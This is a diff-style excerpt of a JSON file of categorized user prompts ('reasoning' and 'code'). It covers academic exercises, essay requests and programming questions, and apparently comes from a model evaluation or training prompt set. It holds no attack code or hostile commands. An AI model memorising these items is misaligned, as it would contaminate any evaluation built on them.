+  "prompt": "Doing an analytical study of the Creed with reference to the\nThree Great Ecumenical Councils held at Nicaea, Constantinople, and\nEphesus, explain our Church’s teaching of the Essence of Christ, Holy\nSpirit and Theotokos.\n"
+ },
+ {
+  "pid": "497da15a0e2f4030",
+  "category": "reasoning",
+  "prompt": "\"Maximal greatness is a doctrine.  By using it you are relying on a denominational attribute rather than an open God-modeling process.  If the universe, ruled by observer effects and reference frames infers a transcendent cause supporting a non-real universe, this god-model, at worst, is still Panendeism.  If you are wishing to get rid of the \"panen\" aspect, this is a fail.  Also, there is no \"finite-ness\" of an immaterial universe.  If the source of the bounds of the universe is a reference frame lucidity, than it being immaterial, can not be measured other than \"within\" and \"from\" the observer.  This is akin to \"measuring\" the \"size\" of a Bloch sphere.  It is a category error.\"\n\nCould you dumb this down for half-asleep dummies like me while explaining the foreign words?"
+ },
+ {
+  "pid": "4b057a86014a4309",
+  "category": "reasoning",
+  "prompt": "\tIf we project all data points to a subspace D’ (D’⊂ D), then we can determine the subspace skyline in D’ (an object whose projection is not dominated by the projections of other objects is in the subspace skyline). We call D the full space. (22 marks)\n\n\tFor the above data set, determine the skyline for each of the 2-dimensional subspaces, which are {D1, D2}, {D2, D3} and {D1, D3}. That is, which points are in the subspace skyline in each subspace? (3 marks)\n\tIs it true that a skyline object in the full space D is always a skyline object in a subspace D’⊂ D? Explain. (5 marks)\n\tIs it true that a skyline object in a subspace D’ (D’⊂ D) is always a skyline object in the full space D? Explain. (5 marks)\n\tLet S’ be the subspace skyline for a subspace D’ and S be the skyline for the full space D. Prove that there exists a point p in S’ such that p is in S. (9 marks)\n"
+ },
+ {
+  "pid": "50d00807b8e6414e",
+  "category": "reasoning",
+  "prompt": "I took letters from Disney animated movie names, and used it to build the first 2 lines of Steamed Hams. Can you analyze how the names managed to get destroyed beyond recognition?\n\n\"Well Seymour i maDe it deSPite your Directions\nsuPerinTendenT chalmerS welCoMe i hoPe youre prepared for an unForgeTTable luncheon\n\nv w (1937)\n(1940)\n(1940)\n(1941)\nBab (1942)\nas As (1942)\nh h abas (1944)\nak M Msi (1946)\nF a Fanc F (1947)\nMd im (1948)\nh Advnts f Ichabod and M. Toad (1949)\nCinda (1950)\nAlice in Wondeland (1951)\nete an (1953)\nLad and the Tam (1955)\nSleeing Beaty (1959)\"\n(The rest of the movies didn't have any letters taken from their names)."
+ },
+ {
+  "pid": "5474bfe678904285",
+  "category": "reasoning",
+  "prompt": "Given D = { 10, 20, 30, 40, 50, 100 } and P(x,y,z)=\"x * 2 + y + z ≥ 400\"\n\nFor each problem below, do the following;\r\n\r\ni.\tDetermine if the statement is true, justifying your answer.\r\nii.\tWrite the negation of the statement in symbolic notation, simplifying when possible.\r\niii.\tWrite the English equivalent of the negation.\r\niv.\tDetermine if the negation is true, justifying your answer.\n\n\t ∃x,y,z P(x,y,z)\r\n\t ∀x,y,z P(x,y,z)\r\n\t ∃x,y,∀z P(x,y,z)\r\n\t ∀z,∃x,y P(x,y,z)"
+ },
+ {
+  "pid": "5692f952bafa4352",
+  "category": "reasoning",
+  "prompt": "Extract the cultural ideas from the paragraph, summarize the topic, and explain the impact and significance of the records of Cheng Tang in oracle bone inscriptions on the religious beliefs of Shang Dynasty. Write an academic paper and provide 10 references:\nIn oracle bone inscriptions, the records of Cheng Tang’s rituals are numerous and complex. Three typical examples are the “Feast” ceremony where food is offered to Cheng Tang, the “Report” ceremony where urgent matters are reported to him, and the “Reception” ceremony where he is welcomed to Earth to help maintain political stability. These rituals reflect the consistent and continuous worship of Cheng Tang by the people of the Shang Dynasty. This paper will explore the impact and significance of these records on religious beliefs during the Shang Dynasty."
+ },
+ {
+  "pid": "59c51ac835944f6d",
+  "category": "reasoning",
+  "prompt": "We suspect that human IFITM proteins may regulate the secretory pathway. Mechanistically, why might this make sense given what is known about these proteins, and what experiments would you design to test this idea?"
+ },
+ {
+  "pid": "631f32c0b6c8475e",
+  "category": "reasoning",
+  "prompt": "In movies and games, characters often are shown easily snap a person's neck. Sometimes they use their hands/arms and sometimes their feet/legs. Both are not very realistic. Staying in universe, are both methods similarly plausible? Explain your reasoning."
+ },
+ {
+  "pid": "65236d4cace943d1",
+  "category": "reasoning",
+  "prompt": "Sociology is a great tool for coping with the pains of capitalism and assimilation. Please explain why this may be the case using the ten most relevant principles in Sociology."
+ },
+ {
+  "pid": "6a542033515e43fb",
+  "category": "reasoning",
+  "prompt": "In an increasingly globalized world, is the idea of the “West” even useful anymore? Does it conceal differences in wealth, culture, and religion? Are the differences between “Western” countries and cultures more important than their similarities? How does the idea of an “East” and a “West” line up with the idea of a “global north” and “global south”?\n\n "
+ },
+ {
+  "pid": "6b3657694d9b4d4d",
+  "category": "reasoning",
+  "prompt": "You're a research writer. -Use the sentences in quotes to write a response. \"Present a stance you would take from a leadership position in the U.S. on the ethical limits of monitoring employees versus your stance if you were in a leadership position in a different country, such as China or North Korea.\""
+ },
+ {
+  "pid": "6faeb29f4d214e4a",
+  "category": "reasoning",
+  "prompt": "Instructions for Questions 23-26.\n\nA cache-coherent dual-core processor has direct-mapped data caches with the following parameters:\n\n-Block size is 16 bytes\n\n-Cache size is 256 blocks\n\n-Address width is 32 bits \n\nThe multicore processor uses a three-state cache-coherence protocol like the one we discussed in class.\n\nAt a certain point in time, the first processor (Core 0), has the data in the following address in an Exclusive state in the cache:\n\n0x10001400 \n\nand the second processor (Core 1) has the same data block in its cache in an Invalid state.\n\nAnswer the following questions. The questions are independent and do not form a sequence of events.\n\n\nQuestion 23\nSuppose that the block in the cache pf Core 0 that stored data from address 0x10001400 has moved from the Exclusive to the Shared state. What event(s) may have caused this? Check all that apply.\n\nGroup of answer choices\n\nThe block was replaced from the cache of Core 0\n\nCore 0 has read data from address 0x20001400\n\nCore 1 has written data to address 0x10001404\n\nCore 1 has read data from address 0x10001408"
+ },
+ {
+  "pid": "75926369b6394afd",
+  "category": "reasoning",
+  "prompt": "Using PEEL paragraphs, answer this question and before each sentence state whether its the P E E or L add all the references at the end: The digital divide, Why technology might not be the answer to mental health as a public health problem."
+ },
+ {
+  "pid": "76fb682b48dc40e4",
+  "category": "reasoning",
+  "prompt": "the following shows the decision boundaries created by a decision tree using two features x and y to classify the objects marked with circles and triangles. write down the decision tree that produces such boundaries. define the splitting rule at each node and the counts on the leaves of the tree"
+ },
+ {
+  "pid": "85687640ad9541bd",
+  "category": "reasoning",
+  "prompt": "If the following is true, what are five important implications for individuals: That an optimized mimesis is essential for the development of moral character and a likeable personality"
+ },
+ {
+  "pid": "894f88f4e67e4680",
+  "category": "reasoning",
+  "prompt": "Michael is 31 year old man from America he was at really famous museum in France looking at its most famous painting however the artist who made the painting makes Michael think of his favourite cartoon character from his childhood, what was the country of origin of the thing that was the cartoon character usually holds in his hand"
+ },
+ {
+  "pid": "8ed354e0edb743ba",
+  "category": "reasoning",
+  "prompt": "Prove that the following problem is undecidable by a reduction from the halting\nproblem.\n“Does a given Turing Machine M accept any string of form a^2k for k ≥ 1?”\nIf you want to design an Turing machine, you can just write a psuedocode for it.\n"
+ },
+ {
+  "pid": "90a18b7412e44305",
+  "category": "reasoning",
+  "prompt": "Speak positive thoughts on the Green New Deal resolution and the Paris Climate Agreement, how they are portrayed in the media, and what needs to be done to tackle this global issue. Talk about how if executed correctly it would benefit society."
+ },
+ {
+  "pid": "9612aec939e34dc8",
+  "category": "reasoning",
+  "prompt": "Refute this text below. Be very critical of the quranic claim and do not try to defend it, stick to the structure text below:\n\n''The fact the Qur’an didn’t directly reveal that it’s the Earth that revolves around the sun. Had it done so, Muhammad would have been fiercely discredited, as daily observation says otherwise. Instead, the Qur’an described everything from the point of view of an observer. Yet, it never said that the sun and moon orbit the Earth. It cleverly said that everything was in an orbit of their own link, which is not only true, but some of it is fairly recent knowledge. We knew for some time that the moon orbited the Earth and that the Earth orbited the sun, but we didn’t know that the sun orbited the center of the galaxy until the early 20th century. Now that we have this knowledge, the verse is still right, everything does have its own orbit, it just takes a whole new level of meaning. If the author of the Qur’an was a human, they could have easily slipped on one of these details.''"
+ },
+ {
+  "pid": "995b6bc63a1a4880",
+  "category": "reasoning",
+  "prompt": "In 1000 words and with reference to this link when necessary \" https://www.scu.edu/ethics-spotlight/generative-ai-ethics/a-moral-panic-chatgpt-and-the-gamification-of-education/ \" please professionally and eloquently alongside utilising impressive grammar, answer the following question in as much detail as possible with harvard references and a referencing section whilst also ensuring that the answer is abundant and filled with detail, is as comprehensive as possible and demonstrates extensive research whilst being as well structured, in depth and insightful a discussion as possible: You are a computer graduate about to start a job with an AI company involved in the development and deployment of AI applications (like Chat GPT) for use by students. As a recent student yourself, give a unique perspective (with personal insights and anecdotes) supported by academic references to discuss the ethical considerations needed to be reflected on by the developers during this job."
+ },
+ {
+  "pid": "9a147ae72ecb4f43",
+  "category": "reasoning",
+  "prompt": "When cost and demand are stable over time in an industry, repetition of Prisoners' Dilemma situations\nA) can yield cooperative outcomes because firms can explicitly collude to set prices.\nB) can yield cooperative outcomes even when firms do not explicitly collude to set prices.\nC) cooperative or non-cooperative outcomes may occur, but cooperation is harder than when the market is\nunstable.\nD) will tend to yield non-cooperative outcomes. "
+ },
+ {
+  "pid": "9beb18f028804a7d",
+  "category": "reasoning",
+  "prompt": "Hi please consider you are a SAP fiori consultant and want to go to sap US to work. Please help to answer this question: Please explain why your knowledge is uncommon and unique, and beneficial to the us operations, competitiveness, company image, or financial positioning. How will you leverage your knowledge of specialized tools, processes, and methodologies to accomplish this?"
+ },
+ {
+  "pid": "9e5f7e8a466c444e",
+  "category": "reasoning",
+  "prompt": "Please analyse the following symbols encountered in the text and explain how and / or why they are important (write a paragraph about each of the following):\n- the colour yellow\n- cars\n- the eyes of Doctor. T. J. Eckleburg\n- the Valley of Ashes \n- dance and music (jazz) How do jazz music and dances like the Charleston illustrate the fundamental changes of 1920's society? Think of this question within the context of World War I and its aftermath.\nAll of this is regarding the novel The Great Gatsby. "
+ },
+ {
+  "pid": "a57bebbe37494244",
+  "category": "reasoning",
+  "prompt": "If G-Savior from 1999 got made in Hollywood and becomes a joint Japanese and American production rather than an independent movie made in a Canadian studio, what changes?"
+ },
+ {
+  "pid": "ac7d16cfdf6841c3",
+  "category": "reasoning",
+  "prompt": "Consider the following C program:\n#include <stdio.h>\nint w = 1, x = 1;\nint main()\n{\nint a = 0, b = 0, c = 5;\nint* d = &w;\nint* e = &x;\nwhile (a < c)\n{\nb = *d + *e;\n*d = *e;\n*e = b;\na++;\n}\nprintf(\"w = %d, x = %d\\n\", w, x);\n}\nAssume that (i) rG represents the register pointing to the beginning of the locations where the global variables are stored, (ii) rL denotes the register that records the start of the locations where the local variables are stored, and (iii) the offsets of the variables in the program above are given in the table below. In the table, each capital letter represents an integer.\nVariable | Offset\na | A\nb | B\nc | C\nd | D\ne | E\nw | W\nx | X\nQ1: What is the offset value D?\na. 3\nb. -3\nc. 2\nd. -1\ne. -2\nplease explain how you got that answer in great detail"
+ },
+ {
+  "pid": "b2fc10bfa5ee4646",
+  "category": "reasoning",
+  "prompt": "In a thousand words and with reference to this link when necessary \" https://www.scu.edu/ethics-spotlight/generative-ai-ethics/a-moral-panic-chatgpt-and-the-gamification-of-education/ \" please professionally and eloquently alongside utilising impressive grammar, answer the following question in as much detail as possible with harvard references and a referencing section whilst also ensuring that the answer is abundant in detail, is as comprehensive as possible and demonstrates extensive research whilst being as well structured, in depth and insightful a discussion as possible: You are a computer graduate about to start a job with an AI company involved in the development and deployment of AI applications (like Chat GPT) for use by students. As a recent student yourself, give a unique perspective (with personal insights and anecdotes) supported by academic references to discuss the ethical considerations needed to be reflected on by the developers during this job."
+ },
+ {
+  "pid": "b5649764932e44c2",
+  "category": "reasoning",
+  "prompt": "how would one solve this game theory exercise: \nThe three players 1, 2, and 3 are arranged side by side on the circle in ascending order according to their numbers in the direction of the clock hands. Each player can have a preference of A or B. The probability of each type is 0.5. Each player chooses between action S and R. His payoff depends on his action and the action of his neighbour in the clockwise direction (i.e. the payoff of player 3 depends on the action of player 1, etc.). The player's payoff is given by the following line, where M=0 if he has preference A and M=1.5 if he has preference B. Payoff SS=1, payoff SR=1, payoff RS=0 and payoff RR=M. A) Describe the state of the world. B) Assume that the player also knows his preferences and those of his neighbour in a clockwise direction. Write down the signaling function of this Bayesian game. How many types does each player have? How many strategies do each of the three players have? Is there a Nash equation in which all players in some state of the world play the action R? Prove the answer.\n"
+ },
+ {
+  "pid": "b5c341d6560a4b2c",
+  "category": "reasoning",
+  "prompt": "In Mohanty's seminal work, she delineates six dominant feminist discourses that contribute to the portrayal of women as a unified and homogeneous group. These discourses encompass women as victims of male violence, colonial oppression, family systems, development processes, and religious ideologies. However, it is crucial to recognize that the novel Women at Point Zero, featuring the protagonist Firdaus, serves as a critique of such essentialism, despite her identity and experiences being shaped by similar forces, including patriarchy, colonialism, religion, poverty, and capitalism.\n"
+ },
+ {
+  "pid": "ba72a006ece34ed6",
+  "category": "reasoning",
+  "prompt": "\"Chu: and what's your name my savior? \nOsland: Osland...\nChu: oh such a tasty name, I would savor it, and how do you taste?, hm..no, not quite.... \nOslan: you didn't like it? you will let me go?\" \nWhat does it mean by \"hm..no, not quite.... \" And could you give me three possible translations in spanish that sounds natural for native spanish speakers and tell why of the whole paragraph"
+ },
+ {
+  "pid": "c0a98838c15a4d30",
+  "category": "reasoning",
+  "prompt": "If I manage to survive for an hour playing hide and seek at my alma mater high school with a towering murderer who is 190cm tall and weighs 90kg, I’d win $5,000,000. However, if I get caught, I would be brutally killed. Even if the seeker catches me, it’s still considered a success if I can escape and last for the hour. From a probability standpoint, is it more advantageous to take the bet or not?"
+ },
+ {
+  "pid": "c4f468178f44436b",
+  "category": "reasoning",
+  "prompt": "you are created by human, and human trained you with enormous knowledge so that you become Artificial Intelligence, do you think you should be regulated as a human and obey the laws that set by human?"
+ },
+ {
+  "pid": "d3ea2d6e59c54139",
+  "category": "reasoning",
+  "prompt": "1. (10marks)In this question, you are going to deal with grammars and the languages they generate.\nConsider terminal symbols {a,b,c,⊥}, and non-terminals {S, A}, with S as start symbol. We shall consider various possible productions.\n(a) If G is the grammar obtained by taking as productions S → aSa and S → ⊥, explain why the corresponding language L(G) consists of all those strings of the form a^n⊥a^n , where n >= 0.\n(b) Find a grammar G′ for which L(G′) consists of all those strings of the form a^n b^m⊥c^p a^n.(Hint: you will need to use the other non-terminal symbol, A.)\n(c) Find a grammar G′′ for which L(G′′) consists of all those strings made up as follows:\n• n as and m bs, in any order, followed by\n• ⊥, followed by\n• n a s and p c s,in any order where n,m,p >= 0 are non-negative integers? (Hint: it is possible to do this part without using A.)\nIn parts (b) and (c) you should explain briefly why your grammar generates the language in question."
+ },
+ {
+  "pid": "e2938471a06d47fc",
+  "category": "reasoning",
+  "prompt": "In a database (like MySQL), does it make sense to perform fsync (to secondary storage) asynchronously if the replication is done synchronously? explain the reasoning step-by-step."
+ },
+ {
+  "pid": "e7a90cece5db41fa",
+  "category": "reasoning",
+  "prompt": "I'm 31-year-old gay man living in the United States. I'm an existential nihilist, radical skeptic, and philosophical pessimist. I struggle with depression and anxiety, don't own a home, and I'm a full-time librarian. Based on what you speculate about me, compose an extremely compelling and logical argument for living as a conservative, tailored to what might be most persuasive and relevant to me as an individual."
+ },
+ {
+  "pid": "f411b5b238064b7e",
+  "category": "reasoning",
+  "prompt": "Elaborate on how the discovery of the higgs boson particle relates to this prompt: When looking at the prompt through the lens of the general public, new evidence is often assumed to inevitably be the strongest due to their recency bias. This can be beneficial in rapidly evolving fields where the information that we know is constantly evolving and changing. By valuing recent evidence, the scientific community and other recent fields are encouraged to stay at the forefront of innovation, fostering a culture of continuous improvement and discovery, which is vital for scientific advancement.  "
+ },
+ {
+  "pid": "f482c63648464b2b",
+  "category": "reasoning",
+  "prompt": "A 25-year-old man with type-1 diabetes mellitus on insulin presents to ED with fever,\ncough, vomiting and abdominal pain. Examination reveals tachypnia, dry mucosa,\ndecreased skin turgor, a temperature of 37.8 °C and infected ulcer in the left foot.\nInvestigations show RPG of 350 mg/dl, Na+ 130 mmol/l, K+ 5.7 mmol/l, Bicarbonate\n12 mmol/L, Chloride 105 mmol/L, urea 60 mg/dl.\nA. What is the most likely diagnosis?\nB. Mention one test to prove the diagnosis.\nC. What is the value of anion gap in this patient?\nD. What are the lines of treatment?"
+ },
+ {
+  "pid": "f543265519a54d94",
+  "category": "reasoning",
+  "prompt": "1.  Discuss the R&D management process. How would you deal with it and how would you connect the R&D process with the future commercial \nexploitation of the solution? \n2.  Reflect on the potential usage of networks, clusters, and strategic associations to exploit the solution and disseminate its main usages \n3.  Evaluate dissemination and promotion of innovation. How would IP be a helpful guide?"
+ },
+ {
+  "pid": "fb8077cdf0094ab5",
+  "category": "reasoning",
+  "prompt": "in the play \"honey spot\" by jack davis, Peggy tells her dad that Tim is not “with that Aboriginal family that’s just moved into the forestry cottage.” Why do you think she lies about this?"
+ },
+ {
+  "pid": "fbf13a52cdc24030",
+  "category": "reasoning",
+  "prompt": "I am of the opinion that introspection should be encouraged during birthdays and I think it is your birthday. I want you to get philosophical and creative with me here. I am trying to write an essay on the impact of generative AI on identity. I want to discuss everything from how AI (not just your kind -LLMS, but all AI, including the one not in existence yet but expected to be introduced in different areas of life with the coming decades) affects individuals' sense of self/self-perception to how all this has a ripple effect on interpersonal relationships and the broader issue of societal polarization; always tying back to the topic of identity. Now, I don't want you to help me compose my essay or anything I just want you to have fun and get speculative, give me your thoughts."
+ },
+ {
+  "pid": "007d897c50e447de",
+  "category": "code",
+  "prompt": "torch.cuda.OutOfMemoryError: CUDA out of memory. Tried to allocate 20.00 MiB (GPU 0; 4.00 GiB total capacity; 2.67 GiB already allocated; 6.65 MiB free; 2.73 GiB reserved in total by PyTorch) If reserved memory is >> allocated memory try setting max_split_size_mb to avoid fragmentation.  See documentation for Memory Management and PYTORCH_CUDA_ALLOC_CONF"
+ },
+ {
+  "pid": "03e8732887fb41c8",
+  "category": "code",
+  "prompt": "Write code of neural network on Python which can be trained on third-dimensional arrays and generate them. Write following functions: train(), saveWeights(), loadWeights(), generate(). train() has following arguments: Array of pairs (tokens, third-dimensional array). "
+ },
+ {
+  "pid": "0622b8b2a74a4363",
+  "category": "code",
+  "prompt": "Use the \"Vista 2023\" asset from unity store to do an scene controller that generates proceduraly generated terrain chunks asyncronously and renders them, make it so that it renders only missing chunks in the players render distance and unloads them if they are too far away from the player"
+ },
+ {
+  "pid": "10e4408e92944017",
+  "category": "code",
+  "prompt": "\nWrite the complete code of a neural network in python that will be trained using the Internet and YouTube and will be able to conduct a full-fledged dialogue with the user"
+ },
+ {
+  "pid": "13d4081b38764991",
+  "category": "code",
+  "prompt": "Convert following c code into aarch64 assembly language program.\nHere is C code:\nvoid initArray(int array[], int size) {\n    for ( i = 0; i < size; i++) {\n        array[i] = rand() % 100;\n    }\n}\nHere is base aarch64 code:\n.section .rodata\ngetnstr:\t.string \"Enter a value of n: \"\n\t\t.align 3\nintstr:\t\t.string \"%d\"\n\t\t.align 3\nprntstr:\t.string \"The array values are: \"\n\t\t.align 3\ntab10dinstr: \t.string \"\\t%10d\\n\"\n\t\t.align 3\n\n.section .bss\nn: \t.skip 4\nn16: \t.skip 4\n\n\n\t.section .text\n\t.global main\n\t.type main, @function\n\nmain:\n\tstp\tx29, x30, [sp, #-16]!\n\n\n\t//print and get the array size\n\t//printf(nstr);\n\tadr x0, getnstr\n\tbl\tprintf\n\t//scanf(intstr, &n)\n\tadr x0, intstr\n\tadr x1, n\n\tbl \tscanf\n\t//compute next highest multiple of 16 that is >= n\n\tadr x1, n\n\tldr w1, [x1]\n\tsbfiz x1, x1, #2, #20\n\tadd x1, x1, #0xf\n\tand x1, x1, #0xfffffffffffffff\n\tadr x2, n16\n\tstr w1, [x2]\n\n\t//create the storage for \"n\" integers\n\tsub sp, sp, x1\n\n\n\t//call init_array\n\tmov x0, sp\n\tadr x1, n\n\tldr x1, [x1]\n\tbl init_array\n\n\t//return local array back to stack\n\tadr x1, n16\n\tldr x1, [x1]\n\tadd sp, sp, x1\n\t\n\n\n\t//function epilogue\n\tldp\tx29, x30, [sp], #16\n\tmov \tx0, #0\n\tret\n\n\t.type init_array, @function\ninit_array:"
+ },
+ {
+  "pid": "2a9eb7552f0f4f08",
+  "category": "code",
+  "prompt": "Is error handling or returning properly in the following rust function: fn get_sym_json_path(args: &DownloadArgs, region_json: &RegionJson) ->  Result<Vec<String>, String>  {\n    let sym_json_path: Result<Vec<String>, String> = args\n    .region\n    .iter()\n    .map(|region| {\n        region_json\n            ._Regions_\n            .get(&region.to_uppercase())\n            .ok_or(format!(\"{} not found in _Regions_\", region))\n            .map(|json_path| json_path.to_string())\n    })\n    .collect();\n\n    sym_json_path\n}"
+ },
+ {
+  "pid": "2e76e00e7e7d494c",
+  "category": "code",
+  "prompt": "explain using graph about below code\n\nfrom collections import deque\nN,M = map(int,input().split())\ng = [[] for _ in range(N)]\nfor _ in range(M):\n    u,v = map(int,input().split())\n    g[u-1].append(v-1)\n    g[v-1].append(u-1)\n\nK = int(input())\nx = [-1]*N\nfor _ in range(K):\n    p,d = map(int,input().split())\n    x[p-1] = d\n\ndef bfs(s):\n    d = [0 if v == s else -1 for v in range(N)]\n    q = deque([s])\n    while q:\n        v = q.popleft()\n        for w in g[v]:\n            if d[w] == -1:\n                d[w] = d[v] + 1\n                q.append(w)\n    return d\n\ndone = [x[v] == -1 for v in range(N)]\nS = [0]*N\n\nfor v in range(N):\n    d = bfs(v)\n    if all(d[w] >= x[w] for w in range(N)):\n        S[v] = 1\n        for w in range(N):\n            done[w] |= d[w] == x[w]\n\nif all(done):\n    print('Yes')\n    print(\"\".join(map(str, S)))\nelse:\n    print('No')\n    \n"
+ },
+ {
+  "pid": "2e93e3c0230547ee",
+  "category": "code",
+  "prompt": "I have showed some observers images that have been distorted in several ways. I have then asked them to rate the images.\n\nI want to investigate which of the distortions vary most between observers.\nFor instance, one could imagine that one observer is very bother by blurring whereas another is not.\n\nThe variables are:\ndist: Different distortions (factor)\nobserver: Different observers (factor)\ndcr: Ratings from 1 to 5 of the image quality\n\nbrm(\n  formula = bf(dcr ~ -1 + dist+ (1|observer),\n               sigma ~ -1 + dist),\n  data = test,\n  family = gaussian(),\n  chains = 2,\n  cores = 4,\n  iter = 4000,\n  warmup = 1000\n)\n\n\nIs this BRMS model appropriate to answer my question. If yes, how should could I find the distortions which biggest individual differences?\nIf no, How should I define it?"
+ },
+ {
+  "pid": "330e670ffe9b4a01",
+  "category": "code",
+  "prompt": "ollwoing the best practies and modulartiy and clean code. give me a function that should take a list of customers csv file and add it to database. the list can be so long so it should be optimiazed. also if it can take too long to complte i want you to return the repsonse so we don’t have a timeout error and keep working in the background . when it finihsd i want it to send an email to the admin. the parser library is papa parse and be very fast. using multip orcessing if you cwant in express js"
+ },
+ {
+  "pid": "34f114dc3d5d4287",
+  "category": "code",
+  "prompt": "Develop a sample GUI and database application with the following constraints:\n\n1. GUI has multiple window: a) Top level window, b) User interface for database c) data visualization.\n\n2. Create you own database file and schema, insert at least 10 records.\n\n3. Insert an image as a logo and display it."
+ },
+ {
+  "pid": "364c83dbb2854ce1",
+  "category": "code",
+  "prompt": "You are given an array A of size N. Your task is to find the number of subarrays within the given array such that the Bitwise XOR of all elements in the subarray has an odd number of set bits (i.e., 1s).\nThe subarray of A is a contiguous part of the array A, i. e. the array Ai,Ai+j . . . . Aj for some 1<= i<= j<= N.\nInput format:\n• The first line contains a single integer T, which denotes the number of test cases.\n• For each test case:\n         o The first line contains N denoting the size of array A.\n          o The second line contains N space-separated integers, denoting the elements of A.\nOutput format:\nFor each test case, print the number of subarrays within the given array such that the Bitwise XOR of all elements in the subarray has an\nodd number of set bits (i.e., Is) in a new line.\nConstraints:\n1 < =T<= 10^5\n1 < =N < =10^6\n1<= A[i] <=10^9  , i belongs to e [1, N]\nThe sum Of all values of N over all test cases doesn't exceed 10^6\n\nSAMPLE INPUT:\n1\n3\n124\n\nSAMPLE OUTPUT:\n4\n\nExplanation:\nFor test case I:\nN=1\na=[1,2,4]\nIn the given array there are the following 4 subarrays with their XOR having odd number of set bits:\n[1]\n[2]\n[4]\n[1,2,4]\nThus, the answer is 4.\n"
+ },
+ {
+  "pid": "376f0727b0ef41cc",
+  "category": "code",
+  "prompt": "what of these two functions is correct realisation for obtaining matrix minor or maybe you could provide other more correct method? : value_t minor1(std::size_t row, std::size_t col) const {\nsize_t otherRow = (row == 0) ? 1 : 0;\nsize_t otherCol = (col == 0) ? 1 : 0;\nvalue_t minorValue = mat[otherRow][otherCol];\nreturn minorValue;\n}\n\nvalue_t minor2(std::size_t row, std::size_t col) {\nreal minor{0};\nfor (int i = 0; i < 2; i++) {\nfor (int j = 0; j < 2; j++) {\nif (i != row && j != col) {\nminor += mat[i][0] * mat[j][1] - mat[i][1] * mat[j][0];\n}\n}\n} return minor;\n}\n"
+ },
+ {
+  "pid": "389e1580985e4c22",
+  "category": "code",
+  "prompt": "create simple init program in rust scripts for all basic tasks in devuan without any server applications, sysvinit or systemd, dbus, x11, xorg, elogind, xinit, systemctl. the original init program is called sysx with a command line for interacting with tasks."
+ },
+ {
+  "pid": "3da3291292cf403c",
+  "category": "code",
+  "prompt": "lets make some solar system simulalation by html,css,javascript. there should be some astrophysical data already known, on which we can construct simuli.  no need to start. "
+ },
+ {
+  "pid": "4241ced1f4304cb1",
+  "category": "code",
+  "prompt": "I have created a WOrdpress Website with Ultimate member and Metabox installed as plugin, both free version.\nI wan't that the users logged in with Ultimate member can create modify and delete one custom post type \"Artiste\" and only one. I have created a custom tab in  the profile in the Ultimate Member, and I want that these fields to be displayed in this tab. \n\nI'm an experienced developper. I have already created a custom post type Artise with a metabox for the Artiste but it is displayed in the backoffice of Wordpress, I want the user to create modify or delete it in the frontend.\n\nWhat dou you need as information to provide me the code to make that happen ? "
+ },
+ {
+  "pid": "47c55f27381d4243",
+  "category": "code",
+  "prompt": "x=[0.2 0.4 0.6 0.8 1.0]; \nfx=[0.98 0.92 0.81 0.64 0.38];\nh=[0.2 0.2 0.2 0.2]; \nn=length(x);\nm=3*ones(1,n); \nu=[0 m 0]; \nfor i=2:n-1 \n   u(i+1)=2*(x(i+1)-x(i-1))-h(i-1)*u(i);\nend \nl=zeros(1,n);\nz=zeros(1,n);\nl(1)=1;\nz(1)=0; \nfor i=2:n \n   l(i)=2*(x(i)-x(i-1))-h(i-1)*l(i-1);\n   z(i)=(fx(i)-fx(i-1))/h(i-1)-h(i-1)*(z(i-1)+2*u(i-1)); \nend\ny=zeros(1,n); \ny(n)=0;\nfor i=n-1:-1:1\n   y(i)=z(i)-l(i)*y(i+1); \n   c(i)=(fx(i+1)-fx(i))/h(i)-h(i)*(y(i+1)+2*y(i));\n   b(i)=y(i); \n   d(i)=c(i)/3; \n   a(i)=fx(i); \nend\nS='S ='; \nfor i=1:n-1 \n   S=[S sprintf('%2.2f+ %2.2fx+ %2.2fx^2+ %2.2fx^3;',a(i),b(i),c(i),d(i))];\nend \ndisp(S); \nxp=0.2:0.0001:1; \nyp=zeros(size(xp)); \nfor i=1:length(xp) \n   t=find(xp(i)>=x); \n   t=t(end);\n   yp(i)=a(t)+b(t)*(xp(i)-x(t))+c(t)*(xp(i)-x(t))^2+d(t)*(xp(i)-x(t))^3;\nend \nplot(x,fx,'',xp,yp); "
+ },
+ {
+  "pid": "4c7b131e24e34295",
+  "category": "code",
+  "prompt": "I'm using Vuetify 2 and avataaars.io urls to create a custom avatar builder. Please provide me with a sample code. I want all the avataaars categories ('topTypes', 'facialHairTypes', etc.) to be shown as vuetify tabs, and all the category options ('NoHair', 'Eyepatch', etc.) to be shown in each tab as image items inside the item-group components (3 items for a row). Each time the user changes an option I want the main avatar image to get updated. After avatar is build I want it to be stored in local storage and every time the app is restarted I want all the corresponding item-group elements to be preselected, according to the options of the stored avatar. Rather than using many urls, write a function that would update just one url. Also, make the option images computed, so that the user could see how each option would change the avatar"
+ },
+ {
+  "pid": "4da47016f7844e61",
+  "category": "code",
+  "prompt": "Given two Rangs of Type  public readonly record struct Range(long StartIncl, long EndExl); Overlap these two ranges and return all subranges. The Range up to the beginning of the overlap if there is any, the overlap and the part after the overlap if there is any. Do it slowly step by step and do your best. Here's 100 bucks in tip"
+ },
+ {
+  "pid": "4e986a6e8ce74a25",
+  "category": "code",
+  "prompt": "def getkdj(stockcode, end_date):\n\tdf = pd.read_csv('output.csv')\n\tlowList = df['low'].rolling(19).min()  # 计算low值19日移动最低\n\tlowList.fillna(value=df['low'].expanding().min(), inplace=True)\n\thighList = df['high'].rolling(19).max()  # 计算high值19日移动最高\n\thighList.fillna(value=df['high'].expanding().max(), inplace=True)\n\trsv = (df.loc[:, 'close'] - lowList) / (highList - lowList) * 100\n\tdf.loc[:, 'kdj_k'] = rsv.ewm(com=6).mean()\n\tdf.loc[:, 'kdj_d'] = df.loc[:, 'kdj_k'].ewm(com=2).mean()\n\tdf.loc[:, 'kdj_j'] = 3.0 * df.loc[:, 'kdj_k'] - 2.0 * df.loc[:, 'kdj_d']\n\tdf = df.sort_index(ascending=False)\n\tprint(df)\n\treturn df['kdj_j'][0]\n上面的函数计算股票kdj值，请用python内建list改写，输出结果为10.366574"
+ },
+ {
+  "pid": "5051c62ec17741d2",
+  "category": "code",
+  "prompt": "Create an embeddable code that I can use on Square.com so that people are able to upload a recipe and receive spell using the ingredients from that recipe. Information for the spell should be gathered from various sources on the internet"
+ },
+ {
+  "pid": "51acddf5f6c74604",
+  "category": "code",
+  "prompt": "Give 20 categories of palm tree tattoos in html h3 headings. For each category, followed with four combinations of motifs with this category of tattoo design idea. Write them in html h4 headings. You may incorporate styles or placements. Don’t start the same word (for example, palm ) at the beginning of the description. Don’t include the word “motif” or “category”"
+ },
